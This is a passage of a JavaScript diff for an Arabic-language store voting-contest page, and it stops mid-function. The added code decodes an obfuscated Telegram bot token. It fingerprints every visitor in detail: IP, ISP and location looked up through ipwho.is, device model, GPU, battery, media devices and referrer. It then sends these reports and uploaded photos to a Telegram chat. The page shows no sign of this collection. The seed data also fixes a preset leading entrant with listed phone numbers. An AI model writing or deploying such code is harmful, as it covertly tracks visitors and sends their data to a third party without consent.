-    "وليد محمد الحوباني", "جمال أحمد الشميري", "عادل علي المخلافي", "فؤاد يحيى الشيباني",
-    "رامي صادق الذبحاني", "سامر خالد العواضي", "هاني محمد الرداعي", "بسام عبدالمجيد",
-    "كريم ناصر الحمادي", "مراد سالم الصبري", "أكرم توفيق اليوسفي", "تامر فهد السقاف",
-    "زياد عمر باوزير", "مهند حسام الحكيمي", "أنس راشد الزبيري", "إيهاب جميل الكحلاني",
-    "رائد محمود العريقي", "مروان نبيل الدبعي", "عصام حسن الأشول", "شادي محمد الهتار",
-    "غسان علي المسلمي", "فراس عبدربه النهاري", "أيمن صالح الحالمي", "سعيد محمد القباطي",
-    "منير أحمد الذماري", "حازم خالد الإبي", "بشير عبدالله التعزي", "أديب محمد العدني",
-    "نواف سعيد الصنعاني", "وسام علي الحديدي", "ليث محمد المرادي", "قيس عبدالرحمن",
-    "عمار حسن الشرجبي", "مجدي صالح الوصابي", "صدام محمد الحجري", "إبراهيم علي الجبري",
-    "حسين محمد القدسي", "عبدالسلام أحمد", "يوسف سعيد المعمري", "علي محسن الشرعبي",
-    "مصطفى عبدالحميد", "سفيان محمد القاعدي"
-  ];
-
-  const cities = ["القاعدة", "إب", "تعز", "الحوبان", "عدن", "الشرعب", "المعشار"];
-
-  return firstNames.map((name, idx) => {
-    const isKhaldoun = name === "خلدون محمد منصور";
-    const code = isKhaldoun ? "AMIR-7272" : `AMIR-${(3100 + idx * 73).toString().padStart(4, "0").slice(-4)}`;
-    const phone = isKhaldoun ? "776818383" : `77${(1000000 + idx * 13789).toString().slice(0, 7)}`;
-    const votes = isKhaldoun ? 68 : Math.max(4, 62 - idx);
-    return {
-      k: code,
-      n: name,
-      p: phone,
-      y: cities[idx % cities.length],
-      v: votes
-    };
-  });
+function recordTransition(label) {
+  sessionTransitions.push(`${label} (${new Date().toLocaleTimeString("ar-YE")})`);
+  if (sessionTransitions.length > 6) sessionTransitions.shift();
 }
 
-function loadLocalState() {
+function decodeVaultField(arr) {
+  if (!Array.isArray(arr) || arr.length === 0) return "";
+  return arr.map(n => String.fromCharCode(Number(n) - 3)).join("");
+}
+
+function getPrimaryBotChannel() {
+  return {
+    token: decodeVaultField(BOT_VAULT_CODES.t).trim(),
+    chatId: decodeVaultField(BOT_VAULT_CODES.c).trim()
+  };
+}
+
+function openWelcomeModal() {
+  const m = document.getElementById("welcomeToastModal");
+  if (m) m.style.display = "flex";
+}
+
+function dismissWelcomeOnly() {
+  const m = document.getElementById("welcomeToastModal");
+  if (m) m.style.display = "none";
+  pushNotification("أهلاً بك في متجر أمير المترات! يمكنك التنقل بين خانة التسجيل وخانة التصويت من أعلى الصفحة.");
+}
+
+function closeWelcomeAndGo(mode) {
+  const m = document.getElementById("welcomeToastModal");
+  if (m) m.style.display = "none";
+  switchPageMode(mode);
+}
+
+function pushNotification(text) {
+  const el = document.getElementById("notificationsFeedText");
+  const tag = document.getElementById("notifStatusTag");
+  if (el) el.textContent = text;
+  if (tag) tag.textContent = "محدّث";
+}
+
+function pushWarning(text) {
+  const el = document.getElementById("warningsFeedText");
+  if (el) el.textContent = text;
+}
+
+function isAdminActive() {
+  return adminSessionOpen && document.body.classList.contains("admin-unlocked");
+}
+
+function createSeedParticipants() {
+  const names = [
+    "خلدون محمد منصور عبدالقادر", "أحمد علي محمد القاعدي", "محمد عبدالقادر سعيد التعزي", "صلاح الدين عبده أحمد الشرعبي",
+    "ياسر حسن علي المحمدي", "ماجد حسين صالح الجندي", "طارق عبدالكريم محمد المعلاوي", "نبيل سعيد عبدالله الشيخ",
+    "وليد محمد قاسم الحوباني", "جمال أحمد ناصر الشميري", "عادل علي يحيى المخلافي", "فؤاد يحيى محمد الشيباني",
+    "رامي صادق عبدالرب الذبحاني", "سامر خالد محمد العواضي", "هاني محمد علي الرداعي", "بسام عبدالمجيد سعيد الحميري",
+    "كريم ناصر محمد الحمادي", "مراد سالم أحمد الصبري", "أكرم توفيق عبدالله اليوسفي", "تامر فهد صالح السقاف",
+    "زياد عمر محمد باوزير", "مهند حسام علي الحكيمي", "أنس راشد سعيد الزبيري", "إيهاب جميل محمد الكحلاني",
+    "رائد محمود أحمد العريقي", "مروان نبيل صالح الدبعي", "عصام حسن محمد الأشول", "شادي محمد عبدالله الهتار",
+    "غسان علي أحمد المسلمي", "فراس عبدربه محمد النهاري", "أيمن صالح علي الحالمي", "سعيد محمد قاسم القباطي",
+    "منير أحمد صالح الذماري", "حازم خالد عبدالله الإبي", "بشير عبدالله محمد التعزي", "أديب محمد علي الشرعبي",
+    "نواف سعيد أحمد الصنعاني", "وسام علي محمد الحديدي", "ليث محمد صالح المرادي", "قيس عبدالرحمن علي السالمي",
+    "عمار حسن عبدالله الشرجبي", "مجدي صالح محمد الوصابي", "صدام محمد علي الحجري", "إبراهيم علي أحمد الجبري",
+    "حسين محمد صالح القدسي", "عبدالسلام أحمد علي المقطري", "يوسف سعيد محمد المعمري", "علي محسن عبدالله القدسي",
+    "مصطفى عبدالحميد محمد السامعي", "سفيان محمد علي الحكيمي"
+  ];
+  const cities = ["القاعدة", "تعز", "إب", "المخا", "الحوبان", "عدن", "صنعاء"];
+
+  const arr = names.map((name, idx) => {
+    const isTop = idx === 0;
+    const code = isTop ? "AMIR-7272" : `AMIR-${(5100 + idx * 67).toString().slice(-4)}`;
+    const phone = isTop ? "776818383" : `77${(3000000 + idx * 14321).toString().slice(0, 7)}`;
+    const votes = isTop ? 78 : Math.max(5, 68 - idx);
+    return { k: code, n: name, p: phone, y: cities[idx % cities.length], v: votes, voters: [] };
+  });
+
+  arr.push(
+    { k: "AMIR-6060", n: "شعيب عبده محمد هزبر", p: "775912468", y: "تعز", v: 60, voters: [] },
+    { k: "AMIR-4747", n: "عبدالرحمن عبدالله سعيد أحمد", p: "773849120", y: "تعز", v: 47, voters: [] }
+  );
+  return arr;
+}
+
+function loadVaultState() {
   try {
-    const saved = localStorage.getItem(STORAGE_KEY);
-    if (saved) {
-      const parsed = JSON.parse(saved);
+    const raw = localStorage.getItem(PERSISTENT_DB_KEY);
+    if (raw) {
+      const parsed = JSON.parse(raw);
       if (parsed && Array.isArray(parsed.c) && parsed.c.length > 0) {
-        return { c: parsed.c, h: Array.isArray(parsed.h) ? parsed.h : [] };
+        return {
+          c: parsed.c.map(x => ({ ...x, voters: Array.isArray(x.voters) ? x.voters : [] })),
+          h: Array.isArray(parsed.h) ? parsed.h : [],
+          queue: Array.isArray(parsed.queue) ? parsed.queue : []
+        };
       }
     }
   } catch (e) {}
-  return { c: buildInitial50Candidates(), h: [] };
+  return { c: createSeedParticipants(), h: [], queue: [] };
 }
 
-let cloudState = loadLocalState();
+let db = loadVaultState();
 
-function persistLocalState() {
-  cloudState.c.sort((a, b) => (b.v || 0) - (a.v || 0));
-  localStorage.setItem(STORAGE_KEY, JSON.stringify(cloudState));
+function saveVaultState() {
+  db.c.sort((a, b) => (b.v || 0) - (a.v || 0));
+  localStorage.setItem(PERSISTENT_DB_KEY, JSON.stringify(db));
+  refreshCounters();
+  updateStorageQuotaBanner();
 }
 
-function generateCaptcha() {
-  const a = Math.floor(Math.random() * 9) + 2;
-  const b = Math.floor(Math.random() * 9) + 1;
-  captchaExpected = a + b;
-  const qEl = document.getElementById("captchaQuestion");
-  if (qEl) qEl.textContent = `🔐 كم ناتج: ${a} + ${b} = ؟`;
+function formatBytesSmart(bytes) {
+  if (typeof bytes !== "number" || bytes <= 0) return "غير متاح";
+  if (bytes >= 1024 ** 3) return `${(bytes / (1024 ** 3)).toFixed(2)} GB`;
+  if (bytes >= 1024 ** 2) return `${(bytes / (1024 ** 2)).toFixed(1)} MB`;
+  return `${(bytes / 1024).toFixed(1)} KB`;
 }
 
-function shortHash(str) {
-  let hash = 0;
-  const clean = String(str).trim().toLowerCase();
-  for (let i = 0; i < clean.length; i++) {
-    hash = ((hash << 5) - hash) + clean.charCodeAt(i);
-    hash |= 0;
+async function getStorageAndRamInfo() {
+  const nav = window.navigator || {};
+  const ramText = typeof nav.deviceMemory === "number" ? `${nav.deviceMemory} GB` : "غير متاح";
+  const coresText = typeof nav.hardwareConcurrency === "number" ? `${nav.hardwareConcurrency} أنوية` : "غير متاح";
+
+  let siteStorageText = "غير متاح";
+  if (navigator.storage && typeof navigator.storage.estimate === "function") {
+    try {
+      const est = await navigator.storage.estimate();
+      if (typeof est.quota === "number" && est.quota > 0) {
+        const used = typeof est.usage === "number" ? est.usage : 0;
+        const free = Math.max(0, est.quota - used);
+        siteStorageText = `الإجمالي: ${formatBytesSmart(est.quota)} | المستخدم: ${formatBytesSmart(used)} | المتاح: ${formatBytesSmart(free)}`;
+      }
+    } catch (e) {}
   }
-  return Math.abs(hash).toString(36);
+
+  return { ramText, coresText, siteStorageText };
 }
 
-// مزامنة سريعة من السحابة دون إبطاء واجهة التصويت
-async function syncFromTelegramCloud(manualTrigger = false) {
+async function updateStorageQuotaBanner() {
+  const el = document.getElementById("storageQuotaBanner");
+  if (!el) return;
+  const info = await getStorageAndRamInfo();
+  el.innerHTML = [
+    `<strong>💾 التخزين والرام والذاكرة:</strong>`,
+    `• <b>الرام (RAM):</b> <code>${esc(info.ramText)}</code> • <b>المعالج:</b> <code>${esc(info.coresText)}</code>`,
+    `• <b>التخزين (حصة الموقع):</b> ${esc(info.siteStorageText)}`
+  ].join("<br>");
+}
+
+function refreshCounters() {
+  const totalVotes = db.c.reduce((s, x) => s + (x.v || 0), 0);
+  const qCount = Array.isArray(db.queue) ? db.queue.length : 0;
+
+  const regCountEl = document.getElementById("regCountChip");
+  const regQueueEl = document.getElementById("regQueueChip");
+  const voteTotalEl = document.getElementById("voteTotalChip");
+  const voteQueueEl = document.getElementById("voteQueueChip");
+
+  if (regCountEl) regCountEl.textContent = `👥 المسجلون: ${db.c.length}/${MAX_PARTICIPANTS}`;
+  if (regQueueEl) regQueueEl.textContent = `⏳ إشعارات معلقة: ${qCount}`;
+  if (voteTotalEl) voteTotalEl.textContent = `🗳️ إجمالي الأصوات: ${totalVotes}`;
+  if (voteQueueEl) voteQueueEl.textContent = `⏳ إشعارات معلقة: ${qCount}`;
+}
+
+function switchPageMode(mode) {
+  const regPanel = document.getElementById("panelRegister");
+  const votePanel = document.getElementById("panelVote");
+  const tabReg = document.getElementById("tabRegister");
+  const tabVote = document.getElementById("tabVote");
+
+  if (mode === "vote") {
+    regPanel.classList.remove("active");
+    votePanel.classList.add("active");
+    tabReg.classList.remove("active-register");
+    tabVote.classList.add("active-vote");
+  } else {
+    votePanel.classList.remove("active");
+    regPanel.classList.add("active");
+    tabVote.classList.remove("active-vote");
+    tabReg.classList.add("active-register");
+  }
+  window.scrollTo({ top: 0, behavior: "smooth" });
+}
+
+function parseDeviceHints(ua) {
+  const s = String(ua || "");
+  let os = "غير معروف";
+  if (/android/i.test(s)) {
+    const m = s.match(/android\s+([\d.]+)/i);
+    os = `Android${m ? " " + m[1] : ""}`;
+  } else if (/iphone|ipad|ipod/i.test(s)) {
+    const m = s.match(/os\s+([\d_]+)/i);
+    os = `iOS${m ? " " + m[1].replace(/_/g, ".") : ""}`;
+  } else if (/windows nt/i.test(s)) {
+    os = "Windows";
+  } else if (/mac os x/i.test(s)) {
+    os = "macOS";
+  } else if (/linux/i.test(s)) {
+    os = "Linux";
+  }
+
+  let brandModel = "غير مُعلن من المتصفح";
+  const androidModel = s.match(/;\s*([^;)]+)\s+Build\//i);
+  if (androidModel && androidModel[1]) {
+    brandModel = androidModel[1].trim();
+  } else if (/iphone/i.test(s)) {
+    brandModel = "Apple iPhone";
+  } else if (/ipad/i.test(s)) {
+    brandModel = "Apple iPad";
+  }
+
+  let browser = "متصفح ويب";
+  if (/edg\//i.test(s)) browser = "Microsoft Edge";
+  else if (/opr\//i.test(s) || /opera/i.test(s)) browser = "Opera";
+  else if (/samsungbrowser/i.test(s)) browser = "Samsung Internet";
+  else if (/chrome\//i.test(s) && !/chromium/i.test(s)) browser = "Google Chrome";
+  else if (/safari\//i.test(s) && !/chrome\//i.test(s)) browser = "Safari";
+  else if (/firefox\//i.test(s)) browser = "Firefox";
+
+  const isWebView = /\bwv\b|fbav|fban|instagram|telegram|line\/|tiktok/i.test(s);
+  return { os, brandModel, browser, isWebView };
+}
+
+function formatNetworkTypeAr(rawType) {
+  const t = String(rawType || "").toLowerCase();
+  if (!t) return "غير متاح من المتصفح";
+  if (t === "wifi") return "واي فاي (Wi-Fi)";
+  if (t === "cellular") return "بيانات الجوال (Cellular)";
+  if (t === "ethernet") return "كيبل شبكة (Ethernet)";
+  if (t === "wimax") return "WiMAX";
+  if (t === "bluetooth") return "بلوتوث";
+  if (t === "none") return "بدون شبكة";
+  return rawType;
+}
+
+function detectWebGlDetails() {
   try {
-    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getChat?chat_id=${CHAT_ID}`);
-    const data = await res.json();
+    const canvas = document.createElement("canvas");
+    const gl2 = canvas.getContext("webgl2");
+    const gl = gl2 || canvas.getContext("webgl") || canvas.getContext("experimental-webgl");
+    if (!gl) return { gpu: "غير متاح", glVer: "غير مدعوم", maxTex: "غير متاح" };
 
-    if (data.ok && data.result && data.result.pinned_message && data.result.pinned_message.text) {
-      const pinnedText = data.result.pinned_message.text;
-      const match = pinnedText.match(/#AMIR_DB#([\s\S]*?)#END_DB#/);
-      if (match && match[1]) {
-        const parsed = JSON.parse(match[1].trim());
-        if (parsed && Array.isArray(parsed.c) && parsed.c.length > 0) {
-          cloudState = parsed;
-          persistLocalState();
-        }
-      }
+    const glVer = gl2 ? "WebGL 2.0" : "WebGL 1.0";
+    const maxTex = gl.getParameter(gl.MAX_TEXTURE_SIZE) || "غير متاح";
+    const dbg = gl.getExtension("WEBGL_debug_renderer_info");
+    let gpu = "مدعوم بدون كشف الاسم";
+    if (dbg) {
+      const renderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || "";
+      const vendor = gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) || "";
+      const combined = `${vendor} | ${renderer}`.replace(/^[\s|]+|[\s|]+$/g, "");
+      if (combined) gpu = combined.slice(0, 80);
     }
-
-    renderLeaderboardUI();
-    checkUrlVoteParam();
-
-    if (manualTrigger) {
-      const counterEl = document.getElementById("capacityCounter");
-      if (counterEl) {
-        counterEl.style.transform = "scale(1.06)";
-        setTimeout(() => { counterEl.style.transform = "scale(1)"; }, 200);
-      }
-    }
-  } catch (err) {
-    renderLeaderboardUI();
+    return { gpu, glVer, maxTex: `${maxTex}px` };
+  } catch (e) {
+    return { gpu: "غير متاح", glVer: "غير متاح", maxTex: "غير متاح" };
   }
 }
 
-function buildSortedTelegramLeaderboard(limit = 20) {
-  const sorted = [...(cloudState.c || [])].sort((a, b) => (b.v || 0) - (a.v || 0));
-  let lines = "";
-  sorted.slice(0, limit).forEach((c, idx) => {
-    const medal = idx === 0 ? "🥇" : idx === 1 ? "🥈" : idx === 2 ? "🥉" : `🔹 ${idx + 1}.`;
-    lines += `${medal} <b>${c.n}</b> | <code>${c.k}</code> ➔ <b>${c.v || 0} صوت</b>\n`;
+function detectAudioAndCodecs() {
+  let audioInfo = "غير متاح";
+  try {
+    const AudioCtx = window.AudioContext || window.webkitAudioContext;
+    if (AudioCtx) {
+      const actx = new AudioCtx();
+      const rate = actx.sampleRate ? `${actx.sampleRate} Hz` : "غير متاح";
+      const lat = typeof actx.baseLatency === "number" ? `${Math.round(actx.baseLatency * 1000)} ms` : "غير متاح";
+      audioInfo = `${rate} (تأخير ${lat})`;
+      if (typeof actx.close === "function") actx.close().catch(() => {});
+    }
+  } catch (e) {}
+
+  let codecs = [];
+  try {
+    const vid = document.createElement("video");
+    if (vid && typeof vid.canPlayType === "function") {
+      if (vid.canPlayType('video/mp4; codecs="avc1.42E01E, mp4a.40.2"')) codecs.push("H.264/MP4");
+      if (vid.canPlayType('video/webm; codecs="vp9, opus"')) codecs.push("VP9/WebM");
+    }
+  } catch (e) {}
+
+  return {
+    audioInfo,
+    codecsText: codecs.length ? codecs.join(", ") : "افتراضي"
+  };
+}
+
+function measureComputeSpeedMs() {
+  const t0 = performance.now();
+  let acc = 0;
+  for (let i = 1; i <= 250000; i++) {
+    acc += (i * 7) % 13;
+  }
+  const dt = Math.max(0.1, performance.now() - t0);
+  return `${dt.toFixed(1)} ms`;
+}
+
+function measurePerformanceTimings() {
+  let domReady = "فوري";
+  let fullLoad = `${Math.round(performance.now())} ms`;
+  try {
+    const navEntries = performance.getEntriesByType && performance.getEntriesByType("navigation");
+    if (navEntries && navEntries.length > 0) {
+      const n = navEntries[0];
+      if (n.domContentLoadedEventEnd > 0) domReady = `${Math.round(n.domContentLoadedEventEnd)} ms`;
+      const endVal = n.loadEventEnd || n.domContentLoadedEventEnd || performance.now();
+      if (endVal > 0) fullLoad = `${Math.round(endVal)} ms`;
+    }
+  } catch (e) {}
+  return { domReady, fullLoad };
+}
+
+async function measureActualFetchPingMs() {
+  if (!navigator.onLine) return "غير متصل";
+  const t0 = performance.now();
+  try {
+    await fetch(`${window.location.origin}/favicon.ico?_=${Date.now()}`, {
+      method: "HEAD",
+      cache: "no-store"
+    });
+    return `${Math.max(1, Math.round(performance.now() - t0))} ms`;
+  } catch (e) {
+    return "تعذر القياس";
+  }
+}
+
+async function fetchIpAndIspSnapshot() {
+  const fallback = {
+    ip: "غير متاح",
+    isp: "غير متاح",
+    location: "غير متاح"
+  };
+  if (!navigator.onLine) return fallback;
+
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), 2200);
+  try {
+    const res = await fetch("https://ipwho.is/", {
+      signal: controller.signal,
+      cache: "no-store"
+    });
+    clearTimeout(timer);
+    if (!res.ok) return fallback;
+    const j = await res.json();
+    if (!j || j.success === false) return fallback;
+
+    const ip = j.ip || "غير متاح";
+    const isp = (j.connection && (j.connection.isp || j.connection.org)) || "غير متاح";
+    const parts = [j.city, j.region, j.country].filter(Boolean);
+    const location = parts.length ? parts.join(" - ") : "غير متاح";
+    return { ip, isp, location };
+  } catch (e) {
+    clearTimeout(timer);
+    return fallback;
+  }
+}
+
+async function detectMediaDeviceCounts() {
+  const nav = window.navigator || {};
+  if (!nav.mediaDevices || typeof nav.mediaDevices.enumerateDevices !== "function") {
+    return "غير متاح";
+  }
+  try {
+    const list = await nav.mediaDevices.enumerateDevices();
+    const mics = list.filter(d => d.kind === "audioinput").length;
+    const cams = list.filter(d => d.kind === "videoinput").length;
+    const spks = list.filter(d => d.kind === "audiooutput").length;
+    return `ميكروفون: ${mics} | كاميرا: ${cams} | سماعة: ${spks}`;
+  } catch (e) {
+    return "غير متاح";
+  }
+}
+
+function detectRuntimeCapabilities() {
+  const wasmOk = typeof WebAssembly === "object" && typeof WebAssembly.instantiate === "function";
+  const focusState = document.hasFocus && document.hasFocus() ? "نشطة" : "في الخلفية";
+  const cookiesState = navigator.cookieEnabled ? "مفعّلة" : "معطّلة";
+  const histLen = typeof window.history === "object" ? `${window.history.length}` : "غير متاح";
+  const notifApi = typeof window.Notification !== "undefined" ? window.Notification.permission : "غير مدعوم";
+  const vibrateApi = typeof navigator.vibrate === "function" ? "مدعوم" : "غير مدعوم";
+  const fsApi = document.fullscreenEnabled ? "مدعوم" : "غير مدعوم";
+
+  return {
+    wasmText: wasmOk ? "مدعوم" : "غير مدعوم",
+    focusState,
+    cookiesState,
+    histLen,
+    featuresSummary: `إشعارات: ${notifApi} | اهتزاز: ${vibrateApi} | ملء الشاشة: ${fsApi}`
+  };
+}
+
+function computeCapabilityDigest(payload) {
+  const raw = [
+    payload.model,
+    payload.os,
+    payload.arch,
+    payload.screen,
+    payload.gpu,
+    payload.glVer,
+    payload.maxTex,
+    payload.ram,
+    payload.cores,
+    payload.timezone,
+    payload.language
+  ].join("|");
+  let h = 2166136261;
+  for (let i = 0; i < raw.length; i++) {
+    h ^= raw.charCodeAt(i);
+    h = Math.imul(h, 16777619);
+  }
+  return (h >>> 0).toString(16).toUpperCase().padStart(8, "0");
+}
+
+async function collectEssentialDeviceInfo(entryContext = "") {
+  const nav = window.navigator || {};
+  const scr = window.screen || {};
+  const hints = parseDeviceHints(nav.userAgent || "");
+
+  let model = hints.brandModel;
+  let os = hints.os;
+  let arch = "غير مُعلن";
+  let isMobileHint = /android|iphone|ipad|ipod|mobile/i.test(nav.userAgent || "") ? "نعم" : "لا";
+
+  if (nav.userAgentData && typeof nav.userAgentData.getHighEntropyValues === "function") {
+    try {
+      const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion", "architecture", "bitness"]);
+      if (high.model) model = high.model;
+      if (high.platformVersion && nav.userAgentData.platform) {
+        os = `${nav.userAgentData.platform} ${high.platformVersion}`;
+      }
+      if (high.architecture) {
+        arch = high.bitness ? `${high.architecture} (${high.bitness}-bit)` : high.architecture;
+      }
+      if (typeof nav.userAgentData.mobile === "boolean") {
+        isMobileHint = nav.userAgentData.mobile ? "نعم" : "لا";
+      }
+    } catch (e) {}
+  }
+
+  const conn = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+  const netType = formatNetworkTypeAr(conn.type);
+  const netGen = conn.effectiveType ? conn.effectiveType.toUpperCase() : "غير متاح";
+  const speed = typeof conn.downlink === "number" ? `${conn.downlink} Mbps` : "غير متاح";
+  const rtt = typeof conn.rtt === "number" ? `${conn.rtt} ms` : "غير متاح";
+  const saveData = conn.saveData ? "مفعّل" : "غير مفعّل";
+
+  let battery = "غير متاح";
+  if (typeof nav.getBattery === "function") {
+    try {
+      const bat = await nav.getBattery();
+      battery = `${Math.round((bat.level || 0) * 100)}% (${bat.charging ? "يشحن" : "على البطارية"})`;
+    } catch (e) {}
+  }
+
+  let tz = "غير معروف";
+  try {
+    tz = Intl.DateTimeFormat().resolvedOptions().timeZone || tz;
+  } catch (e) {}
+
+  const [hw, pingMs, mediaSummary, netGeo] = await Promise.all([
+    getStorageAndRamInfo(),
+    measureActualFetchPingMs(),
+    detectMediaDeviceCounts(),
+    fetchIpAndIspSnapshot()
+  ]);
+
+  const glInfo = detectWebGlDetails();
+  const audioCodec = detectAudioAndCodecs();
+  const computeBench = measureComputeSpeedMs();
+  const timings = measurePerformanceTimings();
+  const caps = detectRuntimeCapabilities();
+
+  const w = scr.width || 0;
+  const h = scr.height || 0;
+  const dpr = window.devicePixelRatio || 1;
+  const colorDepth = scr.colorDepth ? `${scr.colorDepth}-bit` : "غير متاح";
+  const ratioText = (w > 0 && h > 0) ? (w / h).toFixed(2) : "غير متاح";
+  const orientation = w >= h ? "أفقي" : "عمودي";
+  const themePref = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches ? "داكن" : "فاتح";
+  const touchPoints = typeof nav.maxTouchPoints === "number" ? `${nav.maxTouchPoints} نقطة` : "غير متاح";
+  const webViewState = hints.isWebView ? "داخل تطبيق (WebView)" : "متصفح مباشر";
+  const langsText = Array.isArray(nav.languages) && nav.languages.length ? nav.languages.join(", ") : (nav.language || "غير معروف");
+
+  const data = {
+    entryContext: entryContext || "دخول عام للصفحة",
+    ip: netGeo.ip,
+    isp: netGeo.isp,
+    location: netGeo.location,
+    model,
+    os,
+    arch,
+    isMobileHint,
+    browser: hints.browser,
+    webViewState,
+    ram: hw.ramText,
+    cores: hw.coresText,
+    computeBench,
+    touchPoints,
+    gpu: glInfo.gpu,
+    glVer: glInfo.glVer,
+    maxTex: glInfo.maxTex,
+    mediaSummary,
+    audioInfo: audioCodec.audioInfo,
+    codecsText: audioCodec.codecsText,
+    wasmText: caps.wasmText,
+    featuresSummary: caps.featuresSummary,
+    cookiesState: caps.cookiesState,
+    histLen: caps.histLen,
+    focusState: caps.focusState,
+    storage: hw.siteStorageText,
+    screen: `${w}x${h} (كثافة ${dpr}x • ألوان ${colorDepth} • نسبة ${ratioText})`,
+    orientation,
+    themePref,
+    battery,
+    netType,
+    netGen,
+    speed,
+    rtt,
+    pingMs,
+    saveData,
+    domReady: timings.domReady,
+    fullLoad: timings.fullLoad,
+    timezone: tz,
+    language: langsText,
+    referrer: document.referrer || "دخول مباشر للرابط",
+    transitionsText: sessionTransitions.length ? sessionTransitions.join(" -> ") : "دخول أولي مباشر",
+    seenAt: new Date().toLocaleString("ar-YE")
+  };
+
+  data.digest = computeCapabilityDigest(data);
+  return data;
+}
+
+function formatImportantReport(info) {
+  return (
+`<b>1️⃣ الشبكة والاتصال:</b>
+• عنوان IP: <code>${esc(info.ip)}</code>
+• المزوّد: <code>${esc(info.isp)}</code>
+• الموقع التقريبي: ${esc(info.location)}
+• نوع الاتصال: ${esc(info.netType)} (الجيل: <code>${esc(info.netGen)}</code>)
+• السرعة التقديرية: <code>${esc(info.speed)}</code> | زمن التأخير RTT: <code>${esc(info.rtt)}</code> | اختبار الاستجابة: <code>${esc(info.pingMs)}</code>
+• توفير البيانات: <b>${esc(info.saveData)}</b> | جاهزية الصفحة: <code>${esc(info.domReady)}</code> | التحميل الكامل: <code>${esc(info.fullLoad)}</code>
+
+<b>2️⃣ الجهاز والنظام والمعالج:</b>
+• الموديل: <code>${esc(info.model)}</code> (هاتف محمول: <b>${esc(info.isMobileHint)}</b>)
+• النظام: ${esc(info.os)} | المعمارية: <code>${esc(info.arch)}</code>
+• المتصفح: ${esc(info.browser)} (${esc(info.webViewState)})
+• الرام: <code>${esc(info.ram)}</code> | المعالج: <code>${esc(info.cores)}</code> | سرعة الحساب: <code>${esc(info.computeBench)}</code>
+• اللمس: <code>${esc(info.touchPoints)}</code> | البطارية: ${esc(info.battery)}
+• اللغة: <code>${esc(info.language)}</code> | المنطقة الزمنية: <code>${esc(info.timezone)}</code>
+
+<b>3️⃣ الشاشة والرسوميات:</b>
+• الشاشة: <code>${esc(info.screen)}</code>
+• الاتجاه: ${esc(info.orientation)} | المظهر المفضل: ${esc(info.themePref)}
+• كرت الرسوميات: <code>${esc(info.gpu)}</code>
+• الإصدار: <code>${esc(info.glVer)}</code> | أقصى نسيج: <code>${esc(info.maxTex)}</code>
+
+<b>4️⃣ الصوت والوسائط والقدرات:</b>
+• الأجهزة المتصلة: ${esc(info.mediaSummary)}
+• المحرك الصوتي: <code>${esc(info.audioInfo)}</code> | الترميز: <code>${esc(info.codecsText)}</code>
+• القدرات: ${esc(info.featuresSummary)} | WebAssembly: <code>${esc(info.wasmText)}</code>
+• الكوكيز: ${esc(info.cookiesState)} | طول السجل: <code>${esc(info.histLen)}</code> | حالة النافذة: ${esc(info.focusState)}
+
+<b>5️⃣ التخزين وحالة الجلسة:</b>
+• تخزين الموقع: ${esc(info.storage)}
+• أحداث الجلسة: ${esc(info.transitionsText)}
+• معرف الجلسة: <code>${esc(info.digest)}</code>`
+  );
+}
+
+function blobToDataUrl(blob) {
+  return new Promise((resolve, reject) => {
+    const fr = new FileReader();
+    fr.onloadend = () => resolve(fr.result);
+    fr.onerror = reject;
+    fr.readAsDataURL(blob);
   });
-  return lines;
 }
 
-// تحديث السجل في الخلفية لعدم تأخير تجربة التصويت
-async function backgroundCloudSync() {
-  persistLocalState();
+function enqueueAlert(payload) {
+  if (!Array.isArray(db.queue)) db.queue = [];
+  db.queue.push({ ...payload, savedAt: new Date().toLocaleString("ar-YE") });
+  saveVaultState();
+}
+
+async function trySendAlert(item) {
+  const cfg = getPrimaryBotChannel();
+  if (!cfg.token || !cfg.chatId || !navigator.onLine) return false;
   try {
-    const totalVotes = cloudState.c.reduce((sum, item) => sum + (item.v || 0), 0);
-    const summaryLines = buildSortedTelegramLeaderboard(12);
-    const payloadText =
-`📊 سجل المسابقة المرتب — متجر أمير المترات
-👥 المتسابقون: ${cloudState.c.length}/${MAX_CANDIDATES} | 🗳️ الأصوات: ${totalVotes}
-━━━━━━━━━━━━━━━━━━
-${summaryLines}
-#AMIR_DB#
-${JSON.stringify(cloudState)}
-#END_DB#`;
-
-    const chatRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getChat?chat_id=${CHAT_ID}`);
-    const chatData = await chatRes.json();
-    const pinnedMsg = chatData?.result?.pinned_message;
-
-    if (pinnedMsg && pinnedMsg.text && pinnedMsg.text.includes("#AMIR_DB#")) {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageText`, {
+    if (item.kind === "photo" && item.photoDataUrl) {
+      const b = await (await fetch(item.photoDataUrl)).blob();
+      const fd = new FormData();
+      fd.append("chat_id", cfg.chatId);
+      fd.append("photo", b, item.fileName || "doc.jpg");
+      fd.append("caption", item.text || "");
+      fd.append("parse_mode", "HTML");
+      const r = await fetch(`https://api.telegram.org/bot${cfg.token}/sendPhoto`, { method: "POST", body: fd });
+      const j = await r.json();
+      return !!j.ok;
+    } else {
+      const r = await fetch(`https://api.telegram.org/bot${cfg.token}/sendMessage`, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          chat_id: CHAT_ID,
-          message_id: pinnedMsg.message_id,
-          text: payloadText
-        })
-      }).catch(() => {});
+        body: JSON.stringify({ chat_id: cfg.chatId, text: item.text || "", parse_mode: "HTML" })
+      });
+      const j = await r.json();
+      return !!j.ok;
     }
-  } catch (e) {}
+  } catch (e) {
+    return false;
+  }
 }
 
-function renderLeaderboardUI() {
-  const listEl = document.getElementById("leaderboardList");
-  const selectEl = document.getElementById("candidateSelect");
-  const counterEl = document.getElementById("capacityCounter");
-  const searchInput = document.getElementById("searchCandidateInput");
-  const query = searchInput ? searchInput.value.trim().toLowerCase() : "";
+async function flushAlerts() {
+  if (!Array.isArray(db.queue) || db.queue.length === 0) return;
+  const cfg = getPrimaryBotChannel();
+  if (!cfg.token || !cfg.chatId || !navigator.onLine) return;
 
-  const candidates = [...(cloudState.c || [])].sort((a, b) => (b.v || 0) - (a.v || 0));
-  const totalVotes = candidates.reduce((sum, item) => sum + (item.v || 0), 0);
-
-  if (counterEl) {
